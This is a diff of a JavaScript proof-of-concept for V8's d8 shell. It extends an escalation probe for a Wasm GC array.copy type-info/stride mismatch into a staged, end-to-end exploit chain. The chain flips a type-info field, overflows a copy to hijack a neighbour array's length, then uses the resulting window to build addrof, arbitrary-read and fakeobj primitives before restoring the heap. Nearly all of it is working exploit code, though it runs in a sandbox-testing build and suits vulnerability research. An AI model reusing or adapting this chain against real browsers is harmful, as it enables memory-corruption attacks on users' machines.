@@ -1,16 +1,20 @@
-// Test-API-only escalation probe for the V8 15.8.62.94 Wasm GC array.copy
-// TypeInfo/stride mismatch. Isolated x64 d8 built with
-// v8_enable_memory_corruption_api, run with --sandbox-testing +
-// --allow-natives-syntax.
+// Test-only *end-to-end* chain for the V8 15.8.62.94 Wasm GC array.copy
+// TypeInfo/stride mismatch, run in isolated x64 d8 (--sandbox-testing,
+// --allow-natives-syntax, v8_enable_memory_corruption_api).
 //
-// Step A: with the i8 TypeInfo intact, an array.copy helper call writes exactly
-//         `length` bytes and stays inside the destination.
-// Step B: after flipping only the shared i8 WasmTypeInfo element type to
-//         externref (Map stride byte stays 1), the reference path advances one
-//         4-byte tagged slot per element, so the write spans 4 * length bytes.
-// Step C: aiming that span at the neighbour object restores its Map and enlarges
-//         its length; afterwards plain Wasm reads/writes far cage offsets with
-//         no further use of the corruption API.
+// Stage 1  i8 array.copy helper writes exactly `length` bytes (control).
+// Stage 2  Flipping only WasmTypeInfo.canonical_element_type to externref makes
+//          the reference path advance one 4-byte tagged slot per element, so the
+//          write spans 4 * length bytes: a 3x overflow of the physical payload.
+// Stage 3  Aim that span at the neighbour object's header: keep its Map, enlarge
+//          its raw int32 length. Result: a huge, byte-granular window.
+// Stage 4  Drive the window with pure Wasm (get_u8/set_u8) to
+//            - read a JSArray `elements` pointer,
+//            - addrof a JS object (compare with the test-only oracle),
+//            - follow the pointer to read that object's Map (arbitrary read),
+//            - overwrite the JSArray slot with another object's pointer and
+//              observe JS return it (fakeobj).
+// Stage 5  Restore the victim header and the TypeInfo so the heap is sane again.
 
 d8.file.execute('pocs/lib/wasm-module-builder.js');
 
@@ -22,12 +26,11 @@ if (typeof Sandbox !== 'object' ||
 
 const memory = new DataView(new Sandbox.MemoryView(0, 0x100000000));
 const off = (o) => Sandbox.getAddressOf(o);
-const r32 = (o) => memory.getUint32(o, true);   // o is a cage offset
+const r32 = (o) => memory.getUint32(o, true);
 const w32 = (o, v) => memory.setUint32(o, v, true);
 const r8 = (o) => memory.getUint8(o);
 
 const LEN_SRC = 512, LEN_A = 64, LEN_B = 64, LEN_S = 512, LEN_T = 65536;
-const LEN_X = 64;
 
 const builder = new WasmModuleBuilder();
 const $u8 = builder.addArray(kWasmI8, {mutability: true});
@@ -60,101 +63,109 @@ builder.addFunction('len_u8', makeSig([refT], [kWasmI32]))
 
 const x = builder.instantiate().exports;
 
-// src feeds the crafted bytes, A is the copy destination, B is the victim right
-// after A, S is a sacrificial neighbour that may be overwritten, T is a wide
-// array used for the far access, and src2/A2 are used for the small-span probe.
+// Allocation order matters: A and B must be adjacent, everything the window has
+// to reach is allocated after B, and all of it happens before the flip so the
+// young generation is never collected afterwards.
 const src = x.alloc_u8(LEN_SRC);
 const A = x.alloc_u8(LEN_A);
 const B = x.alloc_u8(LEN_B);
 const S = x.alloc_u8(LEN_S);
 const T = x.alloc_u8(LEN_T);
+const sentinel = {mark: 'one'};
+const sentinel2 = {mark: 'two'};
+const holder = [sentinel];
 const refProbe = x.alloc_ref(1);
 
-const oSrc = off(src), oA = off(A), oB = off(B), oS = off(S), oT = off(T);
-const oR = off(refProbe);
-function dump(o, k) { let s = ''; for (let i = 0; i < k; i += 4) s += r32(o + i) + ' '; return s.trim(); }
-print('LAYOUT src=' + oSrc + ' A=' + oA + ' B=' + oB + ' S=' + oS + ' T=' + oT +
-      ' ref=' + oR);
-print('FIELDS A=[' + dump(oA, 16) + '] B=[' + dump(oB, 16) + ']');
+const oSrc = off(src), oA = off(A), oB = off(B), oT = off(T), oR = off(refProbe);
+const oHolder = off(holder), oSentinel = off(sentinel);
+print('LAYOUT src=' + oSrc + ' A=' + oA + ' B=' + oB + ' T=' + oT +
+      ' holder=' + oHolder + ' sentinel=' + oSentinel);
 
-// Geometry from behaviour: element area start and raw int32 length field.
 x.set_u8(A, 0, 0x5a);
 let header = -1;
 for (let h = 0; h <= 32; h++) if (r8(oA + h) === 0x5a) { header = h; break; }
 let lenField = -1;
 for (let k = 0; k <= 16; k += 4) if (r32(oA + k) === LEN_A) { lenField = k; break; }
 const mapA = r32(oA), mapB = r32(oB);
-print('GEOMETRY header=' + header + ' lenField=' + lenField +
-      ' deltaAB=' + (oB - oA) + ' deltaAT=' + (oT - oA) +
-      ' sameMap=' + (mapA === mapB) + ' mapB=' + mapB);
-if (header < 0 || lenField < 0) throw new Error('geometry not resolved');
-
 const target = oB - oA - header;
-if (target < 0) throw new Error('victim is not after the destination');
+print('GEOMETRY header=' + header + ' lenField=' + lenField +
+      ' deltaAB=' + (oB - oA) + ' target=' + target);
+if (header < 0 || lenField < 0 || target < 0) {
+  throw new Error('geometry not resolved');
+}
 
-// CONTROL: i8 copy of 64 elements touches only A's own payload.
+// Stage 1: control, the untouched i8 helper stays inside the payload.
 for (let i = 0; i < LEN_SRC; i++) x.set_u8(src, i, 0x11);
-for (let i = 0; i < LEN_A; i++) x.set_u8(A, i, 0xaa);
 x.copy_u8(A, 0, src, 0, LEN_A);
 let span = 0;
 while (span < 400 && r8(oA + header + span) === 0x11) span++;
-print('CONTROL untouched=' + (r32(oB) === mapB &&
-      r32(oB + lenField) === LEN_B) + ' measuredSpan=' + span +
-      ' expected=' + LEN_A);
+print('STAGE1 controlSpan=' + span + ' expected=' + LEN_A +
+      ' neighbourIntact=' + (r32(oB) === mapB && r32(oB + lenField) === LEN_B));
 
-// Metadata needed for the flip, read while everything is still consistent.
 const refMap = r32(oR);
 const refTi = r32(refMap + 0x14 - 1);
 const refElem = r32(refTi + 0x8 - 1);
 const ti = r32(mapA + 0x14 - 1);
 const oldElem = r32(ti + 0x8 - 1);
-print('META refElem=' + refElem + ' oldElem=' + oldElem + ' ti=' + ti);
+print('META refElem=' + refElem + ' oldElem=' + oldElem);
 
-// Craft: keep B's Map, keep every copied slot a valid tagged value. The whole
-// source payload is zeroed first so no slot can hold a non-canonical pointer.
+// Stage 2/3: craft the source payload, then flip and copy.
 const kHuge = 0x01000000;            // 16 Mi elements
-const hugeLen = kHuge;               // length is a raw int32
 function put32(at, v) {
   for (let i = 0; i < 4; i++) x.set_u8(src, at + i, (v >>> (8 * i)) & 0xff);
 }
 for (let i = 0; i < LEN_SRC; i++) x.set_u8(src, i, 0);
 put32(target, mapB);
-put32(target + lenField, hugeLen);
-// 4 bytes per element must cover B's whole header, so keep the span minimal.
+put32(target + lenField, kHuge);
 const n = Math.max(21, Math.ceil((target + lenField + 4) / 4) + 1);
-print('CRAFT target=' + target + ' mapB=' + mapB + ' huge=' + hugeLen +
-      ' n=' + n + ' span=' + (4 * n));
+print('STAGE2 n=' + n + ' span=' + (4 * n) + ' huge=' + kHuge);
 
 %WasmTierUpFunction(x.copy_u8);
-print('TIERUP ok');
-
-// Flip only the shared element type; the Map stride byte stays 1.
 w32(ti + 0x8 - 1, refElem);
 print('FLIPPED');
-
-// Targeted hijack: the reference path spans 4 * n bytes, covering B's header.
 x.copy_u8(A, 0, src, 0, n);
-print('AFTER B=[' + dump(oB, 16) + '] mapOk=' + (r32(oB) === mapB) +
-      ' lenOk=' + (r32(oB + lenField) === hugeLen));
-if (r32(oB) !== mapB || r32(oB + lenField) !== hugeLen) {
-  throw new Error('header hijack did not land as predicted');
+print('STAGE3 header=[' + r32(oB) + ',' + r32(oB + 4) + ',' + r32(oB + 8) + ']' +
+      ' mapOk=' + (r32(oB) === mapB) +
+      ' lenOk=' + (r32(oB + lenField) === kHuge) +
+      ' wasmLen=' + x.len_u8(B));
+if (r32(oB) !== mapB || r32(oB + lenField) !== kHuge) {
+  throw new Error('length hijack failed');
 }
 
-// No MemoryView / corruptObjectField from here on: plain Wasm only.
-print('WASM len_u8(B)=' + x.len_u8(B) + ' expected=' + kHuge);
+// Stage 4: everything below uses only Wasm get_u8/set_u8 through the window.
+const base = oB + header;
+function wread32(addr) {
+  let v = 0;
+  for (let k = 0; k < 4; k++) v |= (x.get_u8(B, addr - base) & 0xff) << (8 * k);
+  return v >>> 0;
+}
+function wwrite32(addr, v) {
+  for (let k = 0; k < 4; k++) x.set_u8(B, (addr - base) + k, (v >>> (8 * k)) & 0xff);
+}
 
-const iFar = (oT - oB) + (LEN_T - 1);
-const addr = oB + header + iFar;
-const memVal = r8(addr);
-const wasmVal = x.get_u8(B, iFar) & 0xff;
-print('FAR_READ index=' + iFar + ' addr=' + addr + ' wasm=' + wasmVal +
-      ' memview=' + memVal + ' match=' + (wasmVal === memVal));
+const elemsField = oHolder + 8;          // JSArray::elements
+const elems = wread32(elemsField);        // compressed tagged pointer
+const slot0 = elems - 1 + 8;              // FixedArray element 0
+const addrof = wread32(slot0);
+print('STAGE4 elems=' + elems + ' oracleElems=' + (r32(oHolder + 8)) +
+      ' addrof=' + addrof + ' oracle=' + (oSentinel + 1) +
+      ' match=' + (addrof === oSentinel + 1));
 
-const marker = (memVal + 0x41) & 0xff;
-x.set_u8(B, iFar, marker);
-print('FAR_WRITE addr=' + addr + ' wrote=' + marker + ' observed=' + r8(addr) +
-      ' match=' + (r8(addr) === marker));
+const objMap = wread32(addrof - 1);       // follow the pointer: arbitrary read
+print('STAGE4 followedMap=' + objMap + ' oracleMap=' + r32(oSentinel) +
+      ' match=' + (objMap === r32(oSentinel)));
 
-print('CEILING cage-relative compressed pointers only; span=' + kHuge +
-      ' bytes; no out-of-cage access attempted');
+wwrite32(slot0, off(sentinel2) + 1);      // fakeobj: plant another pointer
+print('STAGE4 fakeobj holder[0]===sentinel2 -> ' + (holder[0] === sentinel2));
+
+// Stage 5: undo the corruption so the heap stays consistent.
+for (let i = 0; i < LEN_SRC; i++) x.set_u8(src, i, 0);
+put32(target, mapB);
+put32(target + lenField, LEN_B);
+x.copy_u8(A, 0, src, 0, n);
+w32(ti + 0x8 - 1, oldElem);
+print('STAGE5 mapOk=' + (r32(oB) === mapB) +
+      ' lenOk=' + (r32(oB + lenField) === LEN_B) +
+      ' typeInfoOk=' + (r32(ti + 0x8 - 1) === oldElem) +
+      ' wasmLen=' + x.len_u8(B));
 print('DONE_NO_CRASH');
